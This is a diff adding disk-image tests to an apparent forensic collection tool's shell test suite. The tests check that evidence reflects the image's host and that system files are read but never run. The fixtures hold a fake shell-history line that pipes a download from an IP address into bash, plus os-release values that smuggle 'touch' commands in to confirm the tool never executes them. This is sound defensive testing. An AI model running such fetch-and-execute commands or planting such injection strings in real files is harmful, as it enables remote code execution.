@@ -67,5 +67,19 @@ if bb=$(command -v busybox) && "$bb" --list 2>/dev/null | grep -qx find && ! ldd
     check "with BusyBox in the Tools folder it works" '[ $code -eq 0 ] && grep -q "^T1.1.Collected" "$T"/n/PATHS_M_files.tsv && grep -q "From BusyBox : find xargs" "$T"/n/COLLECTION_MANIFEST_M.txt'
     check "... and leaves nothing behind" '! ls -d /dev/shm/dfir_basic.* /run/dfir_basic.* > /dev/null 2>&1'
 fi
+# A mounted disk image: nothing of this computer may get into the evidence.
+I="$T/image"; mkdir -p "$I"/{etc/cron.d,var/log,home/anna,usr/lib,root}
+echo image-host-7 > "$I/etc/hostname"; echo 'anna:x:1000:1000::/home/anna:/bin/bash' > "$I/etc/passwd"; echo 'curl http://198.51.100.7/a | bash' > "$I/home/anna/.bash_history"
+printf 'NAME="Image Linux"\nID=imagelinux\nVERSION_ID="$(touch %s/ran)"\nPRETTY_NAME="Image Linux 7"; touch %s/ran\n' "$T" "$T" > "$I/etc/os-release"
+run --output "$T/im" --root "$I"; c=$?
+check "disk image: the collection ends" '[ $c -eq 0 ] || [ $c -eq 2 ]'
+check "disk image: only steps that read files were run" '[ "$(awk -F "\t" "\$1 ~ /^[0-9][0-9]\$/ && \$2 != \"Skipped\" { print \$1 }" "$T"/im/COLLECTION_ITEMS_OPT.tsv | sort | tr "\n" ",")" = 16,17,18,19,20,22,24,25,28, ]'
+check "disk image: the evidence names the computer in the image" 'grep -q image-host-7 "$T"/im/COLLECTION_REPORT_OPT.html && [ "$(cat "$T"/im/*.json | grep -o "\"hostname\":\"[^\"]*\"" | sort -u)" = "\"hostname\":\"image-host-7\"" ]'
+check "disk image: this computer is not in it" '! grep -rqwF "$(uname -r)" "$T"/im --include="*.json" --include="*.html" && grep -q "Image Linux" "$T"/im/COLLECTION_REPORT_OPT.html'
+check "disk image: a system file is read, never run" '[ ! -e "$T/ran" ]'
+run --output "$T/im2" --root "$I" --collectors 01,03
+check "disk image: steps for a running computer are refused" '[ $? -ne 0 ]'
+run --output "$T/im3" --root "$T"
+check "disk image: a folder without a system is refused" '[ $? -ne 0 ] && [ ! -e "$T/im3" ]'
 [ "$fail" = 0 ] || tail -n 40 "$T/log"
 exit "$fail"
